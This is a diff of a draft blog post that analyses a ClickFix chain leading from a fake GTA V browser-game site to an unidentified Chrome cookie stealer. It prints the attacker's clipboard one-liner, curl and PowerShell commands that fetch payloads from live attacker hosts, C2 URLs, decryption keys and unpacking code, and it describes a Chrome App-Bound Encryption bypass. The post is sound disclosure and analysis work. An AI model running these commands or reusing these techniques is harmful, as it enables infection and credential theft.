@@ -1,14 +1,14 @@
 ---
 title: 'From a "GTA V in your browser" link to a Chrome cookie stealer: unpacking a six-layer ClickFix chain'
 date: "2026-12-11"
-description: "I went looking for a browser port of GTA V and got a fake Cloudflare check that wanted me to paste a command into Win+R. So I took the whole chain apart instead. Six layers, one backwards memory image, and a Chrome cookie stealer at the end."
+description: "I was looking for a GTA V browser port and ended up on a fake Cloudflare check that wanted me to paste something into Win+R. So obviously I didn't, and took the whole thing apart instead. Six layers, one image stored backwards, and a Chrome cookie stealer at the end."
 tags: ["malware", "reverse engineering"]
 related: ["how-to-start-reverse-engineering", "reverse-engineering-tools-i-use"]
 draft: true
 # Before publishing (from the draft's editor notes). Remove `draft: true` once these are done.
 # CHECK 1: "How I worked" must describe what was actually done (VM for retrieval + Stage 4 emulation, Stage 6 purely static).
 # CHECK 2: AS215540 / GLOBAL CONNECTIVITY SOLUTIONS LLP / Moscow / AbuseIPDB on 93.94.52.5 came from Part 1 notes, not re-checked.
-# CHECK 3: confirm the lure URLs and redirect flow in "How I found it". Optionally add screenshots with the URL bar visible.
+# CHECK 3: confirm the lure URLs and redirect flow in "How I found it". The playtab screenshot shows /game/gta-5, the text says /playing/gta-5.
 # CHECK 4: look up tophelmetcams.com, payload SHA-256 and imphash on VirusTotal / URLhaus / MalwareBazaar / ThreatFox before calling it "unidentified". Update "So what is it?" if there's a match.
 # CHECK 5: don't host samples or decrypted payloads here. Hashes and keys are enough. Share samples via MalwareBazaar.
 # CHECK 6: consider reporting tophelmetcams.com and 93.94.52.22 (registrar/host abuse, URLhaus) before publishing, and say so in the post.
@@ -17,11 +17,11 @@ draft: true
 ---
 
 > [!CAUTION]
-> Everything below is live malware infrastructure. Links marked **unsafe** go to the real malicious sites and open only after a warning. Don't open them outside an isolated VM, and don't run any of the commands on a real machine.
+> Everything below is live malware infrastructure. Links marked **unsafe** go to the real malicious sites and only open after a warning. Don't open them outside an isolated VM, and don't run any of the commands on your real machine.
 
 ## TL;DR
 
-I went looking for a browser port of GTA V and ended up on a fake Cloudflare "verify you are human" page. It wanted me to paste a command into the Windows Run box. I didn't run it. I took it apart instead, layer by layer:
+So I was looking for a browser port of GTA V that someone made, and instead I ended up on a fake Cloudflare "verify you are human" page that wanted me to paste a command into the Windows Run box. Obviously I didn't run it, I took it apart layer by layer instead:
 
 | # | Layer | Protection | How I got through |
 |---|---|---|---|
@@ -33,41 +33,41 @@ I went looking for a browser port of GTA V and ended up on a fake Cloudflare "ve
 | 5 | 567 KB memory image | CryptoAPI AES-256, ipinfo.io sandbox check | Emulated Stage 4, hooked `CryptImportKey` |
 | 6 | 500 KB final payload | AES-256 again + whole image stored **backwards** | Static: spotted the reversal, reimplemented the loader |
 
-What's at the bottom is a 64-bit C++ **stealer/loader**. It can do:
+At the bottom of all that there's a 64-bit C++ **stealer/loader** that can do:
 - Chrome credential theft, including an **App-Bound Encryption bypass** delivered as injected shellcode over a named pipe
 - PowerShell execution with an **AMSI bypass**
 - MSI installs
 - process injection into `explorer.exe` and `RuntimeBroker.exe`
 - `RunOnce` persistence
 
-It talks to [https://tophelmetcams.com/nfront.php](https://tophelmetcams.com/nfront.php "unsafe: live C2 endpoint of the stealer") with RC4 + Base64-encrypted JSON. I couldn't tie it to a known family with actual evidence, so I'm calling it **unidentified**. Every key, hash and IOC is at the end.
+It talks to [https://tophelmetcams.com/nfront.php](https://tophelmetcams.com/nfront.php "unsafe: live C2 endpoint of the stealer") with RC4 + Base64-encrypted JSON. I couldn't match it to any known family with actual evidence, so for now I'm calling it **unidentified**. All the keys, hashes and IOCs are at the end if that's what you're here for.
 
 ## How I worked
 
-- **Retrieval and the one dynamic step (Stage 4 emulation)** ran in an isolated Windows VM: snapshot, NAT, no shared folders, no shared clipboard.
-- **Everything else was static:** Python (capstone, pefile, cryptography, numpy) on the files. No stage ever ran on a real Windows system. Samples were kept with a `.bin` extension.
+- **Getting the files and the one dynamic step (Stage 4 emulation)** happened in an isolated Windows VM: snapshot, NAT, no shared folders, no shared clipboard.
+- **Everything else was static:** Python (capstone, pefile, cryptography, numpy) on the files. No stage ever ran on a real Windows system, and I kept all samples with a `.bin` extension.
 - **Tools:** IDA Free, Python, gcc, and Mandiant's speakeasy (Stage 4 only).
-- I did this together with Claude (Anthropic's AI assistant). It wrote and ran a lot of the decoding and disassembly scripts while I steered and checked the results. Every claim below is tied to bytes I can reproduce.
+- I worked on this with Claude (Anthropic's AI assistant). I've never seen anything this layered before, so it did the initial deobfuscation with me, and after that I used it to write the Python scripts so the workflow was faster and smoother. Everything else is mine, and every claim below is tied to bytes I can reproduce.
 
 ---
 
 ## How I found it
 
 1. I was searching for a **GTA V browser port** someone had built.
-2. One of the results was a site full of "playable in the browser" versions of big commercial games. That's a classic malware and adware lure, because there's no way those games realistically run in a browser.
+2. One of the results was a site full of "playable in the browser" versions of big commercial games, which is a classic malware/adware lure, because there's no way those games actually run in a browser.
 3. The game page was [https://bigpicture.playtab.fun/playing/gta-5](https://bigpicture.playtab.fun/playing/gta-5 "unsafe: fake browser-game site that leads to the ClickFix page").
 4. Pressing **Play** sent me through an ad chain that ended on [https://rtlevd.otakuprofitlab.pics/?nXMy350DoXZl6TmP3UWTecsB7u](https://rtlevd.otakuprofitlab.pics/?nXMy350DoXZl6TmP3UWTecsB7u "unsafe: fake Cloudflare check that copies a malicious command to your clipboard. Do not paste anything it gives you"), a fake Cloudflare check. The page had already copied a command to my clipboard and told me to "verify" with **Win+R → Ctrl+V → Enter**.
-5. I didn't. I kept the page open (that ended up mattering, see "Mistake 2") and started pulling the payloads.
+5. I didn't. I kept the page open (which ended up mattering, see "Mistake 2") and started pulling the payloads.
 
 ![PlayTab's GTA 5 page with a 'One ad and you're in' popup](/images/blog/clickfix-gta-v-chrome-stealer/playtab.png)
 
-*The "GTA 5 in your browser" page. Press Play, "watch the ad", and you're on your way to the fake Cloudflare check.*
+*The "GTA 5 in your browser" page. You press Play, "watch the ad", and you end up on the fake Cloudflare check.*
 
 ![Fake Cloudflare human verification asking for Win+X, I, Ctrl+V, Enter](/images/blog/clickfix-gta-v-chrome-stealer/fake-cloudflare.png)
 
-*Not the exact page I got. That one's gone now, so this is a similar one from another ClickFix campaign. Same idea, this variant just goes through Win+X → Terminal instead of Win+R.*
+*This isn't the exact page I got, that one is gone now, so here's a similar one from another ClickFix campaign. Same idea, this one just goes through Win+X → Terminal instead of Win+R.*
 
-This is **ClickFix**. The victim runs the attacker's code by themselves. No exploit, no download prompt, nothing for the browser to scan. Everything after that runs as `cmd.exe` and `powershell.exe` under `explorer.exe`.
+This is called **ClickFix**. The victim runs the attacker's code by themselves, so there's no exploit, no download prompt and nothing for the browser to scan. Everything after that runs as `cmd.exe` and `powershell.exe` under `explorer.exe`.
 
 ## Stage 0: the clipboard one-liner
 
@@ -85,39 +85,41 @@ set "__VS_WIN_64BIT=true"& set s=rl& set w=cu& cd %tmp%&& call %w%%s% -sLo %tmp%
 | `"delim%SystemRoot:~-1,1%="` | `"delims="` | Last char of `C:\Windows` is `s` |
 | `for /f … do %i` | Run each line of `with48.txt` | The real command stays off the clipboard |
 
-`%i` (not `%%i`) only works at an interactive prompt, so this was clearly written for the Run dialog. And because the actual command gets fetched from the server, the operator can change it whenever they want without touching the lure.
+`%i` (not `%%i`) only works at an interactive prompt, so this was written for the Run dialog. And since the actual command gets fetched from the server, the operator can change it whenever they want without touching the lure page.
 
 The 93.94.52.x neighbourhood is a hosting range registered to GLOBAL CONNECTIVITY SOLUTIONS LLP (AS215540), geolocated to Moscow.
 
-### Fetching safely, and two mistakes
+### Fetching safely, and three mistakes
 
-**Mistake 1: `curl` isn't curl in PowerShell.** In Windows PowerShell, `curl` is an alias for `Invoke-WebRequest`, so it just asked me for a `Uri`. The fix is `curl.exe`. That's also why the malware runs from cmd.
+**Mistake 1: `curl` isn't curl in PowerShell.** In Windows PowerShell `curl` is an alias for `Invoke-WebRequest`, so it just asked me for a `Uri` like an idiot. You need `curl.exe`, which is also why the malware runs from cmd and not PowerShell.
 
-**Mistake 2: the tokens expire.** My first downloads came back as 0 bytes. The `?token` is issued per visit and it's short-lived. Reloading the lure gave me a fresh one and that worked straight away. Cheap trick, but it screws over anyone who finds the URL in logs later.
+**Mistake 2: the tokens expire.** My first downloads came back as 0 bytes. The `?token` is generated per visit and dies pretty quickly, so I reloaded the lure, got a fresh one and it worked straight away. Cheap trick, but it screws over anyone who finds the URL in logs later.
 
 ```
 curl.exe -L "http://1566454806/670?uVZCn5" -o with48.txt.bin
 curl.exe -L "http://1566454806/671?uVZCn5" -o S506.ps1.bin
 ```
 
-(Same decimal-IP form and curl User-Agent as a real victim would send.)
+(Same decimal IP form and curl User-Agent as a real victim would send.)
+
+**Mistake 3: I didn't notice the second download got cut off.** If you look at the screenshot below, the server said `Content-Length: 556869`, curl died with "Recv failure: Connection was reset" and I ended up with 454,469 bytes. I only noticed this while double checking everything for this post. Luckily the part that got cut off is the very end of the decoy window code, so everything that matters (download, decrypt, run) is in my copy. More on that below.
 
 ![PowerShell in the VM downloading with48.txt and S506.ps1 with curl.exe](/images/blog/clickfix-gta-v-chrome-stealer/gathering-files-inside-vm.png)
 
-*Pulling both stages inside the VM with a fresh token. `with48.txt` is 50 bytes, `S506.ps1` is 454,469. On the right, the start of the word soup.*
+*Pulling both stages inside the VM with a fresh token. `with48.txt` is 50 bytes, `S506.ps1` should be 556,869 but the connection got reset at 454,469. On the right you can see the start of the word soup.*
 
 ## Stages 1–2: the PowerShell loader
 
-**`with48.txt`** is one line: `powershell.exe -w h -nop -ep bypass -File S506.ps1`. Hidden window, no profile, execution policy bypassed.
+**`with48.txt`** is one line: `powershell.exe -w h -nop -ep bypass -File S506.ps1`. So a hidden window, no profile and the execution policy bypassed.
 
-**`S506.ps1`** (454 KB, all on one line) builds its sensitive strings from integer arrays plus an offset:
+**`S506.ps1`** (all on one line, 556,869 bytes according to the server) builds its sensitive strings from integer arrays plus an offset:
 
 ```powershell
 $a=@(-26181,-26165,-26150,-26159,-26152,-26148,-26198,-26156,-26153,-26165,-26157)
 for($i=0;$i -lt $a.Length;$i++){$s+=[char]([int64]$a[$i]+26264)}   # "ScriptBlock"
 ```
 
-Then it runs `[ScriptBlock]::Create(...)` on a 450 KB string made of **16 English words**: `paintedness`, `retropulmonary`, … `pseudobenthonic`. Each word's position in a stored key list is one hex digit, and two words make a byte. Using real words instead of hex or Base64 keeps the entropy looking like normal text. Decoded statically:
+Then it runs `[ScriptBlock]::Create(...)` on a giant string made of **16 English words**: `paintedness`, `retropulmonary`, … `pseudobenthonic`. Each word's position in a stored key list is one hex digit and two words make a byte. Why words and not hex or Base64? Because real words keep the entropy looking like normal text. Decoded statically:
 
 ```python
 key = "paintedness retropulmonary … pseudobenthonic".split()
@@ -126,33 +128,33 @@ stage2 = bytes.fromhex("".join("%x" % key.index(w) for w in blob.split()))
 
 ![S506.ps1 opened in a text editor, a wall of English words](/images/blog/clickfix-gta-v-chrome-stealer/S506.ps1.png)
 
-*`S506.ps1` in a text editor. 454 KB of `hagiographic waterboard starkness reburden`. Totally normal PowerShell.*
+*`S506.ps1` in a text editor. Hundreds of KB of `hagiographic waterboard starkness reburden`, totally normal PowerShell.*
 
-The 20 KB inner script does this:
+My cut off copy decodes to about 20 KB of inner script (the full one would be around 25 KB), and it does this:
 1. Declares Win32 APIs in an `Add-Type` class `TR1991`.
-2. Hides the console with `ShowWindow(GetAncestor(GetConsoleWindow(), GA_ROOT), 0)`. The `GA_ROOT` part handles the case where the console lives inside Windows Terminal.
-3. Downloads [http://93.94.52.22/yrjrs/w46j.bba](http://93.94.52.22/yrjrs/w46j.bba "unsafe: downloads the encrypted Stage 3 payload") with `WebClient.DownloadData`. Static path, no token.
-4. Decrypts it with **AES-256-CBC**: key `vI3tPnPbOaVgwSLaZ0Z/4owKRn0dvBJvTBLoqc5Va6I=` (Base64), and the first 16 bytes of the file as the IV.
-5. Runs it in memory: `VirtualAlloc(RW)` → copy → `VirtualProtect(RWX)` → `CreateThread`, then sleeps forever.
+2. Hides the console with `ShowWindow(GetAncestor(GetConsoleWindow(), 3), 0)`, where `3` is `GA_ROOTOWNER`, and if that returns nothing it just hides the console window itself. My guess is that's for when the console is hosted inside Windows Terminal.
+3. Downloads [http://93.94.52.22/yrjrs/w46j.bba](http://93.94.52.22/yrjrs/w46j.bba "unsafe: downloads the encrypted Stage 3 payload") with `WebClient.DownloadData`. Static path, no token this time.
+4. Decrypts it with **AES-256-CBC**, key `vI3tPnPbOaVgwSLaZ0Z/4owKRn0dvBJvTBLoqc5Va6I=` (Base64) and the first 16 bytes of the file as the IV.
+5. Runs it in memory: `VirtualAlloc(RW)` → copy → `VirtualProtect(RWX)` → `CreateThread`, and then sleeps forever.
 
-There's also a decoy. The script pops a borderless WPF window titled **"CloudTrust Auth"**: a Cloudflare-style logo, "Verifying you are human…" and a progress bar. The victim sits there watching it while the payload loads.
+There's also a decoy. The script pops up a borderless WPF window titled **"CloudTrust Auth"** with a Cloudflare-style logo, "Verifying you are human…" and a progress bar, so the victim just sits there watching it while the payload loads. That window is the part where my copy ends.
 
 ## The IDA detour
 
-I loaded `w46j.bba` into IDA as raw x64 and got nothing but random `dq` values. My first thought was *"most obfuscated malware I've ever seen."* Bro, it wasn't. It was **ciphertext**. The size should've told me right away: 8,336,496 = 16 + 521,030 × 16, which is exactly an IV plus whole AES blocks.
+I loaded `w46j.bba` into IDA as raw x64 and got nothing but random `dq` values, and my first thought was *"most obfuscated malware I've ever seen."* Like bro, it wasn't, it was **ciphertext**. The size should've told me right away: 8,336,496 = 16 + 521,030 × 16, which is exactly an IV plus whole AES blocks.
 
 ![IDA showing w46j.bba as nothing but dq values](/images/blog/clickfix-gta-v-chrome-stealer/ida.png)
 
-*"Most obfuscated malware I've ever seen." Nope, just AES.*
+*"Most obfuscated malware I've ever seen." It was just AES lol.*
 
 > [!TIP]
-> Check entropy and whether the size fits a format *before* you start reversing. Ciphertext and packed code look exactly the same in a disassembler.
+> Check the entropy and whether the size fits some format *before* you start reversing. Ciphertext and packed code look exactly the same in a disassembler.
 
-Side trick: at one point I didn't have the original download at hand, so I rebuilt it byte for byte from IDA's `.asm` export (348k `db/dw/dq` lines). It matched the input SHA-256 IDA had recorded.
+Side note: at one point I didn't have the original download at hand, so I rebuilt it byte for byte from IDA's `.asm` export (348k `db/dw/dq` lines), and it matched the input SHA-256 IDA had recorded.
 
 ## Stage 3: a position-independent XTEA stub with its own PE loader
 
-AES decryption gave valid PKCS7 padding and real x64 code. The stub uses the classic `call`/`[rsp]` trick to find its own address, and then calls a main routine with:
+AES decryption gave valid PKCS7 padding and real x64 code. The stub uses the classic `call`/`[rsp]` trick to find its own address and then calls a main routine with:
 - the encrypted payload at `base+0xE50`
 - the length `0x7F2600`
 - a 16-byte key at `base+0x8D`
@@ -165,39 +167,39 @@ AES decryption gave valid PKCS7 padding and real x64 code. The stub uses the cla
 | `0xC3A` | **XTEA** decipher: 32 rounds, delta `0x9E3779B9` |
 | `0xA6A` | Manual PE loader: relocations (DIR64), imports by name and ordinal, TLS callbacks, entry point |
 
-I reimplemented XTEA in C and in numpy (all 1,041,600 blocks in under a second). The output starts with `MZ`.
+I reimplemented XTEA in C and in numpy (all 1,041,600 blocks in under a second), and the output starts with `MZ`.
 
 ## Stage 4: the LLVM-obfuscated program
 
 | Property | Value |
 |---|---|
-| Type / size | PE32+ GUI, 8,332,800 bytes, `.text` 7.6 MB |
+| Type / size | PE32+ GUI, 8,332,800 bytes, `.text` 7.7 MB |
 | Toolchain | No Rich header, UCRT imports, MinGW-style TLS: consistent with LLVM/MinGW |
 | Imports | 17 KERNEL32 + CRT; nothing for network, crypto or files |
 | Version info | "The Admin Core" / "Admin Handle Validator" / `admin_handle_validator` (fake) |
 | Timestamp | 2025-12-22 13:26:44 UTC |
 
-Over the first 2 MB of `.text`, about one instruction in eight is a `jmp`. The obfuscation has:
+In the first 2 MB of `.text` about one instruction in eight is a `jmp`. The obfuscation has:
 - **control-flow flattening**
 - **junk instructions** (`mov r11, r11`, `xchg r10, r10`, `xor eax, 0`)
 - **constants built at runtime** with XOR
-- a deliberate **CPU-burn loop** that rebuilds a CRC table on every single call. Costs milliseconds on real hardware and minutes in an emulator.
+- a deliberate **CPU-burn loop** that rebuilds a CRC table on every single call, which costs milliseconds on real hardware and minutes in an emulator
 
 ![IDA text view of sub_140001680 full of junk instructions and jumps](/images/blog/clickfix-gta-v-chrome-stealer/0x140001680.png)
 
-*`sub_140001680`. `xchg r10, r10`, `add rax, 0`, a jmp every few lines. All of it to XOR two 64-bit constants together, rotate by 21 and write `0x6C6C642E` plus a zero byte. That's `.dll`. That's the whole function.*
+*`sub_140001680`, full of `xchg r10, r10`, `add rax, 0` and a jmp every few lines. And what does all of it do? It XORs two 64-bit constants, rotates the result by 21 and writes `0x6C6C642E` plus a zero byte, which is just `.dll`.*
 
 ![IDA text view of sub_140051F80 with dead stores and junk moves](/images/blog/clickfix-gta-v-chrome-stealer/0x140051F80.png)
 
-*Same thing in `sub_140051F80`: values stored and read straight back for nothing, `mov rbx, rbx`, `mov rdi, rdi`, then a jump somewhere else.*
+*Same thing in `sub_140051F80`, values getting stored and read straight back for no reason, `mov rbx, rbx`, `mov rdi, rdi` and then a jump somewhere else.*
 
 ![Start of sub_1400F77A0 storing random constants](/images/blog/clickfix-gta-v-chrome-stealer/0x1400F77A0.png)
 
-*Start of `sub_1400F77A0`. Random constants going on and off the stack...*
+*The start of `sub_1400F77A0`, random constants going on and off the stack...*
 
 ![Hex-Rays output of sub_1400F77A0 as a long list of constant assignments](/images/blog/clickfix-gta-v-chrome-stealer/0x1400F77A0-decompilation.png)
 
-*...and the decompiler's take on it: the junk folds away and it's just filling a table with constants that get XOR-decoded later.*
+*...and the decompiler's take on it. The junk folds away and it's just filling a table with constants.*
 
 ![Hex-Rays output of sub_14005AC30, hundreds of calls with offsets](/images/blog/clickfix-gta-v-chrome-stealer/0x14005AC30.png)
 
@@ -205,7 +207,7 @@ Over the first 2 MB of `.text`, about one instruction in eight is a `jmp`. The o
 
 ### Emulating it, and catching the key at the API boundary
 
-Reading 7.6 MB of flattened code by hand wasn't happening, so I ran it under **speakeasy** (in the VM, no network).
+Reading 7.7 MB of flattened code by hand was not happening, so I ran it under **speakeasy** (in the VM, no network).
 - **Run 1** (default 60 s): only CRT start-up and the CRC loop.
 - **Run 2** (1,500 s limit, about 205M instructions): the API log finally showed something.
 
@@ -217,7 +219,7 @@ CryptSetKeyParam(…, KP_IV, 0x50038)
 <access violation writing 0xB>       ; possibly a deliberate anti-emulation fault
 ```
 
-The crash didn't matter. The secrets had already crossed an API boundary. **Run 3** hooked `CryptImportKey` and `CryptSetKeyParam` and dumped the key blob, the IV and the 567 KB buffer:
+The crash didn't even matter, because by then the secrets had already gone through an API call. **Run 3** hooked `CryptImportKey` and `CryptSetKeyParam` and dumped the key blob, the IV and the 567 KB buffer:
 
 - key `c8546ca8bc45f5a2347ea9ed755bc8de42a343d55389a62b68829b49663912f8`
 - IV `b9ecb326b9f2881ae564abac221a4e65`
@@ -235,26 +237,26 @@ User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) … Chrome/120.0.0.0 Safar
 ASN type   <td>   </td>   <span>   </span>   hosting
 ```
 
-The loader fetches ipinfo.io's human-readable page, scrapes the **"ASN type"** cell, and if it says **`hosting`**, the payload never gets decrypted. Sandboxes and cloud VMs almost always sit on hosting ASNs. Detonate this from a VPS and you'll see a harmless program.
+The loader fetches ipinfo.io's human-readable page, scrapes the **"ASN type"** cell, and if it says **`hosting`** the payload never gets decrypted. Sandboxes and cloud VMs almost always sit on hosting ASNs, so if you detonate this from a VPS you'll just see a harmless program.
 
-At this point I assumed the strings were reversed and the rest of the image was laid out normally: code from 0xCC0 to 0x10000, then 501,920 bytes of encrypted payload. I searched that "code" for crypto constants (AES S-box, ChaCha, TEA delta, CRC32, FNV, RC4 init) and found nothing. And that was the end of my first pass.
+At this point I assumed only the strings were reversed and the rest of the image was laid out normally, so code from 0xCC0 to 0x10000 and then 501,920 bytes of encrypted payload. I searched that "code" for crypto constants (AES S-box, ChaCha, TEA delta, CRC32, FNV, RC4 init), found nothing, and that was the end of my first pass.
 
 ## Stage 5, second look: the whole image is backwards
 
-On the second pass I actually disassembled the "code" region properly, and the epilogues looked wrong. Plain offset `0xCC0` reads:
+On the second pass I actually disassembled the "code" region properly and the epilogues looked wrong. Plain offset `0xCC0` reads:
 
 ```
 90 90 90 … 90 c3 5d 40 c4 83 48
 ```
 
-Read **backwards**, that's `48 83 c4 40 5d c3 90 90…`, which is `add rsp,0x40; pop rbp; ret; nop…`. A few bytes later, `ec 81 48 e5 89 48 55` reversed is `push rbp; mov rbp,rsp; sub rsp,…`.
+Read **backwards** that's `48 83 c4 40 5d c3 90 90…`, which is `add rsp,0x40; pop rbp; ret; nop…`. And further in, at plain offset `0xD6C9`, `ec 81 48 e5 89 48 55` reversed is `push rbp; mov rbp,rsp; sub rsp,…`.
 
-So the strings weren't reversed. **The entire image was.** Two more things fell out of that:
+So it wasn't just the strings, **the entire image was reversed**. Two more things fell out of that:
 
-- The last 12 bytes of the buffer are `0C × 12`, which is **PKCS#7 padding**. Stage 4 called `CryptDecrypt` in a way that left the padding in place.
-- So the real image is `R = reverse(stage5[:-12])`, 567,444 bytes.
+- The last 12 bytes of the buffer are `0C × 12`, which is **PKCS#7 padding**, so Stage 4 called `CryptDecrypt` in a way that left the padding in place.
+- That means the real image is `R = reverse(stage5[:-12])`, 567,444 bytes.
 
-Read the right way round, the layout is obvious:
+Read the right way round, the layout is pretty obvious:
 
 | R offset | Content |
 |---|---|
@@ -266,21 +268,21 @@ Read the right way round, the layout is obvious:
 | `0x7A45D` | x64 loader code (unoptimised, frame-pointer style) |
 | `0x8A474` | the config strings above (now forwards) |
 
-That's also why my constant search found nothing: there was no custom cipher to find. The loader code is plain:
+That's also why my constant search found nothing, there was no custom cipher to find. The loader code itself is plain:
 
 | Function | Does |
 |---|---|
 | `0x7A45D` | `pop rcx` (ctx), align the stack, call main |
 | `0x7A474` | `if (gate()) return;` → `unpack(ctx)` → map the PE (`SizeOfImage`, relocations, imports) → call `AddressOfEntryPoint` |
-| `0x8960F` | gate = `0x889EE() \|\| 0x8905C()`. These are the only functions that reference `ipinfo.io`, `ASN type` and `hosting`. |
+| `0x8960F` | gate = `0x889EE() \|\| 0x8905C()`. This is the only code that touches `ipinfo.io`, `ASN type` and `hosting`. I didn't trace every step of it. |
 | `0x7D42B` | unpack: `flags & 1` → decrypt; `flags & 2` → **reverse the output**; `flags & 4` → RWX |
 | `0x7D1C4` | CryptoAPI AES, identified by its argument constants: `PROV_RSA_AES (0x18)`, `CRYPT_VERIFYCONTEXT`, a `PLAINTEXTKEYBLOB {08 02 0000, CALG_AES_256 0x6610, 0x20}`, `KP_IV (1)`, `CryptDecrypt(Final=TRUE)` |
 
-Stage 5 is **the same packer format a second time**: key blob, ciphertext at ctx+0x48, and a "reverse" flag. The Stage 4→5 layer used exactly the same format, and that's how its output ended up backwards in the first place.
+So Stage 5 is **the same packer format a second time**, with a key blob, ciphertext at ctx+0x48 and a "reverse" flag. The Stage 4→5 layer used exactly the same format, and that's how its output ended up backwards in the first place.
 
 ## Stage 6: decryption
 
-Decryption is AES-256-CBC with PKCS#7, then a byte reversal:
+Decryption is AES-256-CBC with PKCS#7 and then a byte reversal:
 - key `79e9642c51f5dced9d7a554c880c01b2028b16ba2977267aa46c18cd11008788`
 - IV `26f2a0e3277fd586f77e190d5eb41f15`
 
@@ -298,7 +300,7 @@ def unpack_stage6(stage5_plain: bytes) -> bytes:
     return out[::-1] if flags & 2 else out
 ```
 
-The padding validated, and the output starts with `MZ\x90\x00`: a 500,736-byte PE.
+The padding validated and the output starts with `MZ\x90\x00`, a 500,736-byte PE. Finally.
 
 ## The final payload
 
@@ -314,13 +316,13 @@ The padding validated, and the output starts with `MZ\x90\x00`: a 500,736-byte P
 | PDB / resources / overlay | none |
 | `.data` entropy | 6.97: about 14 KB of encrypted tables |
 
-**The import table is a decoy.** It lists 296 KERNEL32 functions (`SetComputerNameW`, `BuildCommDCBW`, `GetFirmwareEnvironmentVariableW`…). They only get called, with all-zero arguments, inside opaque predicates that never fire. For example, the RC4 routine calls a dozen of them `if (buffer_pointer == 0x8888)`. Import-based classifiers just see a weird but boring console program. The real APIs come from DLL names built as stack strings, an FNV-1a-64 hash routine, and an encrypted API-name table.
+**The import table is a decoy.** It lists 296 KERNEL32 functions (`SetComputerNameW`, `BuildCommDCBW`, `GetFirmwareEnvironmentVariableW`…), but they only get called with all-zero arguments, inside opaque predicates that never fire. For example the RC4 routine calls a bunch of them `if (buffer_pointer == 0x8888)`. So anything that judges the file by its imports just sees a weird but boring program. The real APIs come from DLL names built as stack strings, an FNV-1a-64 hash routine and an encrypted API name table.
 
-The `.rdata` section is also padded with keyboard-mash strings (`hCeGp94llpsyUk1f5`, `UIHAUIGFHEASHGSA`, `aeiuaeihu`…) that nothing references.
+The `.rdata` section is also padded with keyboard-mash strings (`hCeGp94llpsyUk1f5`, `UIHAUIGFHEASHGSA`, `aeiuaeihu`…) that nothing references, idk who they thought they were fooling with that.
 
 ### Three string-protection schemes
 
-I found each one by building an RIP-relative cross-reference index (from the `.pdata` function list) of every code reference into the high-entropy `.data` region. Pairs of references fell out of that: "blob + key" passed together into the same few functions.
+I found each one by building an RIP-relative cross-reference index (from the `.pdata` function list) of every code reference into the high-entropy `.data` region. Pairs of references fell out of that, a "blob + key" passed together into the same few functions.
 
 1. **RC4** (`0x37CA0`): textbook KSA and PRGA, wrapped in the junk branches from above. Used for NUL-separated string tables and for C2 traffic.
 2. **A table container** (`0x3C290` / `0x3C550`): `u32 count; count × {u32 type, u32 len}; data…`. Entries of type 4 are RC4'd with a 16-byte key that's passed **per call**, so the same table can use different keys for different entries.
@@ -335,11 +337,11 @@ for r in range(47, -1, -1):
     v0, v1 = v1, t
 ```
 
-It's shaped like TEA but has no delta constant. And that's exactly why a constant-based crypto scan misses it.
+It's shaped like TEA but there's no delta constant, which is exactly why a constant-based crypto scan misses it.
 
 ### Decrypted configuration
 
-**C2 table** (`0x76C50`; the entries use three different keys):
+**C2 table** (`0x76C50`; the entries use four different keys):
 
 ```
 tophelmetcams.com
@@ -388,11 +390,11 @@ Function `0x3A10` builds and sends the beacon:
 1. A JSON-like object whose **keys are 8-hex-digit tokens** (`44EFF14D`, `23811AAC`, …). The tokens come from a 108-entry RC4 table, so the field names tell you nothing.
 2. **RC4** with a 31-byte key: `10dda87d124c6c60368b7b814dad0279c3c7f03e86d58df8d9458523b24ea1`.
 3. Standard **Base64**. The alphabet gets generated at runtime (A–Z, a–z, 0–9, `+`, `/`), so it never shows up as a string.
-4. **POST** to [https://tophelmetcams.com/nfront.php](https://tophelmetcams.com/nfront.php "unsafe: live C2 endpoint of the stealer") as `application/x-www-form-urlencoded`, with a Vivaldi UA. A second endpoint, `nback.php?a=%s`, is probably for tasks or results.
+4. **POST** to [https://tophelmetcams.com/nfront.php](https://tophelmetcams.com/nfront.php "unsafe: live C2 endpoint of the stealer") as `application/x-www-form-urlencoded` with a Vivaldi UA. There's a second endpoint, `nback.php?a=%s`, which is probably for tasks or results.
 
 ### The embedded Chrome App-Bound Encryption bypass
 
-Chrome 127+ protects cookie and password keys with **App-Bound Encryption**. The key in `Local State` can only be unwrapped by Chrome's elevation service, and only for a caller that is Chrome itself. The payload's answer to that is a Feistel-encrypted x64 shellcode blob (6,640 bytes). Decrypted, it contains:
+Since Chrome 127, cookie and password keys are protected with **App-Bound Encryption**. The key in `Local State` can only be unwrapped by Chrome's elevation service, and only for a caller that is Chrome itself. This payload's answer to that is a Feistel-encrypted x64 shellcode blob (6,640 bytes), and decrypted it contains:
 
 ```
 "app_bound_encrypted_key":"
@@ -402,14 +404,14 @@ CoCreateInstance  CoSetProxyBlanket  SysAllocStringByteLen  CryptStringToBinaryA
 \\.\pipe\
 ```
 
-The main payload sets up a **named-pipe server** and serves this blob from it (function `0x8F60`). Put that together with the `chrome.exe` path and the injection code, and the flow is (inferred, not executed):
+The main payload sets up a **named-pipe server** and serves this blob from it (function `0x8F60`). If you put that together with the `chrome.exe` path and the injection code, the flow is most likely this (inferred, I didn't run it):
 1. Start or inject into Chrome.
 2. From inside Chrome, call the elevation service over COM to decrypt the App-Bound key.
-3. Pipe the key back to the stealer.
+3. Send the key back to the stealer through the pipe.
 
-Two more embedded blobs:
-- a 3 KB x64 PE-mapping stub (Feistel-encrypted)
-- a 2.5 KB **32-bit** shellcode loader (RC4-encrypted in `.rdata`), most likely for injection into the SysWOW64 `explorer.exe`
+There are two more embedded blobs:
+- a 3 KB x64 PE-mapping stub (Feistel-encrypted, with its own key)
+- a 2.5 KB **32-bit** shellcode loader (RC4-encrypted in `.rdata`), most likely for injecting into the SysWOW64 `explorer.exe`
 
 ### Capability summary
 
@@ -426,9 +428,9 @@ Two more embedded blobs:
 
 ## So what is it?
 
-**Unidentified.** I compared what I could against the families that usually sit behind ClickFix: Lumma, StealC, Vidar, Rhadamanthys, Amatera/ACR. Their documented C2 formats and config layouts don't match `nfront.php` / `nback.php`, hex-token JSON keys and RC4+Base64 bodies. And I'm not gonna name a family on vibes.
+**Unidentified.** I compared what I could against the families that usually sit behind ClickFix (Lumma, StealC, Vidar, Rhadamanthys, Amatera/ACR), and their documented C2 formats and config layouts don't match `nfront.php` / `nback.php`, hex-token JSON keys and RC4+Base64 bodies. And I'm not gonna name a family based on vibes.
 
